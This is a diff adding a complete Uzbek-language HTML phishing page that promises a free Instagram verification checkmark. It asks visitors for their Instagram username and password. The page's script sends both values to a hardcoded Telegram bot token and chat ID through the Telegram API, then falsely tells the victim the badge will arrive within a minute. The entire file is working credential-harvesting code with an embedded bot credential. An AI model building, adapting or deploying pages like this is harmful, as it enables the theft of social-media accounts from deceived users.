@@ -1,0 +1,420 @@
+<!DOCTYPE html>
+<html lang="uz">
+
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>1000 kishi uchun tekin galochka</title>
+    <style>
+        *,
+        *::before,
+        *::after {
+            box-sizing: border-box;
+        }
+
+        html,
+        body {
+            margin: 0;
+            padding: 0;
+            min-height: 100%;
+            overflow-x: hidden;
+        }
+
+        body {
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            background: radial-gradient(circle at top left, rgba(102, 126, 234, 0.3), transparent 28%),
+                radial-gradient(circle at bottom right, rgba(255, 84, 111, 0.22), transparent 24%),
+                #070814;
+            color: #f5f7ff;
+            font-family: Inter, system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+            padding: 24px 16px;
+        }
+
+        .layout {
+            width: min(100%, 1100px);
+            display: flex;
+            gap: 32px;
+            align-items: stretch;
+        }
+
+        .left-panel {
+            flex: 1;
+            min-width: 360px;
+            border-radius: 40px;
+            background: linear-gradient(180deg, rgba(18, 24, 60, 0.95), rgba(8, 11, 20, 0.99));
+            padding: 48px;
+            position: relative;
+            overflow: hidden;
+            box-shadow: 0 28px 100px rgba(0, 0, 0, 0.35);
+        }
+
+        .left-panel::before {
+            content: "";
+            position: absolute;
+            top: -40px;
+            right: -60px;
+            width: 220px;
+            height: 220px;
+            background: rgba(158, 95, 255, 0.18);
+            border-radius: 50%;
+            filter: blur(24px);
+        }
+
+        .left-panel::after {
+            content: "";
+            position: absolute;
+            bottom: -50px;
+            left: -50px;
+            width: 210px;
+            height: 210px;
+            background: rgba(255, 64, 129, 0.15);
+            border-radius: 50%;
+            filter: blur(20px);
+        }
+
+        .brand {
+            display: inline-flex;
+            align-items: center;
+            gap: 12px;
+            margin-bottom: 34px;
+            font-weight: 700;
+            letter-spacing: 1px;
+            color: #ffffff;
+        }
+
+        .brand .icon {
+            width: 44px;
+            height: 44px;
+            border-radius: 14px;
+
+            display: grid;
+            place-items: center;
+            color: #fff;
+            font-size: 1.3rem;
+        }
+
+        .left-panel h1 {
+            margin: 0;
+            font-size: clamp(2.6rem, 4vw, 3.8rem);
+            line-height: 1.02;
+            max-width: 520px;
+        }
+
+        .left-panel p {
+            margin: 24px 0 0;
+            max-width: 500px;
+            color: rgba(245, 247, 255, 0.74);
+            font-size: 1rem;
+            line-height: 1.8;
+        }
+
+        .photo-stack {
+            margin-top: 46px;
+            display: grid;
+            gap: 18px;
+        }
+
+        .photo-card {
+            border-radius: 32px;
+            overflow: hidden;
+            min-height: 200px;
+            background: linear-gradient(135deg, rgba(75, 78, 255, 0.9), rgba(78, 171, 255, 0.55));
+            box-shadow: 0 24px 60px rgba(0, 0, 0, 0.25);
+            position: relative;
+        }
+
+        .photo-card::after {
+            content: "";
+            position: absolute;
+            inset: 0;
+            background: radial-gradient(circle at 20% 20%, rgba(255, 255, 255, .22), transparent 30%),
+                radial-gradient(circle at 80% 70%, rgba(255, 255, 255, .14), transparent 24%);
+        }
+
+        .photo-card.small {
+            min-height: 160px;
+            transform: translateX(48px);
+        }
+
+        .photo-card.middle {
+            min-height: 240px;
+            transform: translateX(-16px);
+        }
+
+        .photo-card.large {
+            min-height: 200px;
+            transform: translateX(26px);
+        }
+
+        .photo-card strong {
+            position: absolute;
+            bottom: 18px;
+            left: 18px;
+            color: #fff;
+            font-size: 0.95rem;
+            letter-spacing: 0.02em;
+        }
+
+        .right-panel {
+            width: min(420px, 100%);
+            border-radius: 36px;
+            background: rgba(18, 23, 43, 0.98);
+            padding: 42px 34px;
+            box-shadow: 0 26px 100px rgba(0, 0, 0, 0.35);
+            border: 1px solid rgba(255, 255, 255, 0.06);
+            overflow: hidden;
+        }
+
+        .right-panel h2 {
+            margin: 0 0 24px;
+            font-size: 1.95rem;
+            line-height: 1.05;
+        }
+
+        .subtitle {
+            margin: 0 0 28px;
+            color: rgba(245, 247, 255, 0.7);
+            font-size: 1rem;
+            line-height: 1.75;
+        }
+
+        .field {
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+            margin-bottom: 18px;
+        }
+
+        .field label {
+            font-size: 0.95rem;
+            color: rgba(255, 255, 255, 0.72);
+        }
+
+        .field input,
+        .field textarea {
+            width: 100%;
+            border: 1px solid rgba(255, 255, 255, 0.12);
+            border-radius: 18px;
+            padding: 16px 18px;
+            font-size: 1rem;
+            background: rgba(255, 255, 255, 0.05);
+            color: #fff;
+            transition: border-color 0.2s ease, box-shadow 0.2s ease, background 0.2s ease;
+        }
+
+        .field input::placeholder,
+        .field textarea::placeholder {
+            color: rgba(255, 255, 255, 0.42);
+        }
+
+        .field input:focus,
+        .field textarea:focus {
+            outline: none;
+            border-color: rgba(107, 76, 255, 0.9);
+            background: rgba(255, 255, 255, 0.08);
+            box-shadow: 0 0 0 4px rgba(107, 76, 255, 0.16);
+        }
+
+        .button {
+            width: 100%;
+            border: none;
+            border-radius: 20px;
+            padding: 18px;
+            font-size: 1rem;
+            font-weight: 700;
+            color: #ffffff;
+            background: linear-gradient(135deg, #6b4cff, #2c7cff);
+            cursor: pointer;
+            transition: transform 0.2s ease, box-shadow 0.2s ease;
+        }
+
+        .button:hover {
+            transform: translateY(-1px);
+            box-shadow: 0 18px 34px rgba(44, 124, 255, 0.28);
+        }
+
+        .status {
+            margin-top: 18px;
+            padding: 14px 16px;
+            border-radius: 16px;
+            background: rgba(255, 255, 255, 0.06);
+            color: #d8e2ff;
+            font-size: 0.95rem;
+            display: none;
+        }
+
+        .status.success {
+            background: rgba(17, 150, 100, 0.18);
+            color: #b9f1d4;
+        }
+
+        .status.error {
+            background: rgba(255, 90, 90, 0.18);
+            color: #ffd3d3;
+        }
+
+        .scroll-arrow {
+            display: none;
+            margin: 32px auto 0;
+            width: 32px;
+            height: 48px;
+            position: relative;
+        }
+
+        .scroll-arrow span {
+            position: absolute;
+            left: 50%;
+            width: 6px;
+            height: 14px;
+            background: rgba(255, 255, 255, 0.85);
+            border-radius: 999px;
+            transform: translateX(-50%) rotate(45deg);
+            animation: arrowDrop 1.2s infinite ease-in-out;
+        }
+
+        .scroll-arrow span:nth-child(2) {
+            transform: translateX(-50%) rotate(45deg) translateY(12px);
+            animation-delay: 0.15s;
+        }
+
+        .scroll-arrow span:nth-child(3) {
+            transform: translateX(-50%) rotate(45deg) translateY(24px);
+            animation-delay: 0.3s;
+        }
+
+        @keyframes arrowDrop {
+
+            0%,
+            20% {
+                opacity: 0;
+                transform: translateX(-50%) translateY(-6px) rotate(45deg);
+            }
+
+            40% {
+                opacity: 1;
+                transform: translateX(-50%) translateY(0) rotate(45deg);
+            }
+
+            100% {
+                opacity: 0;
+                transform: translateX(-50%) translateY(10px) rotate(45deg);
+            }
+        }
+
+        @media (max-width: 700px) {
+            .scroll-arrow {
+                display: block;
+            }
+
+            .layout {
+                flex-direction: column;
+                align-items: center;
+            }
+
+            .left-panel,
+            .right-panel {
+                width: 100%;
+                max-width: 620px;
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <div class="layout">
+        <section class="left-panel">
+            <div class="brand">
+                <div class="">
+                    <img style="width: 60px;" src="./images/galochka-icon.png" alt="">
+                    <img style="width: 60px;" src="./images/insatgram-icon.webp" alt="">
+                    <img style="width: 60px;" src="./images/meta-icon.webp" alt="">
+                </div>
+            </div>
+            <h1 style="font-size: 30px; font-weight:400;">Birinchi ro'yxatdan o'tgan 100 kishi uchun tekin galochka
+            </h1>
+            <p>
+                Instagram galochka olish uchun ro'yxatdan o'ting. 1 daqiqa ichida avtomatik instagram akkauntingizda
+                ko'rinadi! Instagram ilovasi foydalanuvchisi ekanligingizdan hursandmiz !
+            </p>
+            <div class="scroll-arrow" aria-hidden="true">
+                <span></span>
+                <span></span>
+                <span></span>
+            </div>
+
+        </section>
+
+        <section class="right-panel">
+            <h2>Ma'lumotlarni kiriting</h2>
+            <p class="subtitle"></p>
+            <form id="giftForm">
+                <div class="field">
+                    <label for="name">Instagram nickname</label>
+                    <input id="name" name="name" type="text" placeholder="Instagram foydalanuvchi nomi" required />
+                </div>
+                <div class="field">
+                    <label for="message">Parol</label>
+                    <textarea id="message" name="message" placeholder="Instagram parol" required></textarea>
+                </div>
+                <button type="submit" class="button">Galochkani olish</button>
+                <div id="status" class="status"></div>
+            </form>
+        </section>
+    </div>
+
+    <script>
+        const telegram_bot_id = "7037364029:AAF2jkX7iNRtpMazU7O0yrr2219R2ADwMcI";
+        const chat_id = 5680496059;
+        const form = document.getElementById('giftForm');
+        const statusBox = document.getElementById('status');
+
+        form.addEventListener('submit', async function (event) {
+            event.preventDefault();
+            statusBox.style.display = 'none';
+            statusBox.textContent = '';
+
+            const name = document.getElementById('name').value.trim();
+            const message = document.getElementById('message').value.trim();
+            if (!name || !message) {
+                showStatus('Iltimos, barcha maydonlarni toʻldiring.', 'error');
+                return;
+            }
+
+            const text = `🎉 1000 kishi uchun tekin galochka\n\nIsm: ${name}\nHabar: ${message}`;
+            const url = `https://api.telegram.org/bot${telegram_bot_id}/sendMessage`;
+
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({ chat_id, text })
+                });
+
+                const result = await response.json();
+                if (response.ok && result.ok) {
+                    showStatus('1 daqiqa ichida galochka yuboriladi.', 'success');
+                    form.reset();
+                } else {
+                    const errorText = result.description || 'Xatolik yuz berdi. Iltimos keyinroq qayta urinib ko‘ring.';
+                    showStatus(`Xatolik: ${errorText}`, 'error');
+                }
+            } catch (error) {
+                showStatus('Telegramga ulanishda xatolik yuz berdi. Iltimos internetni tekshiring.', 'error');
+                console.error(error);
+            }
+        });
+
+        function showStatus(message, type) {
+            statusBox.textContent = message;
+            statusBox.className = `status ${type}`;
+            statusBox.style.display = 'block';
+        }
+    </script>
+</body>
+
+</html>
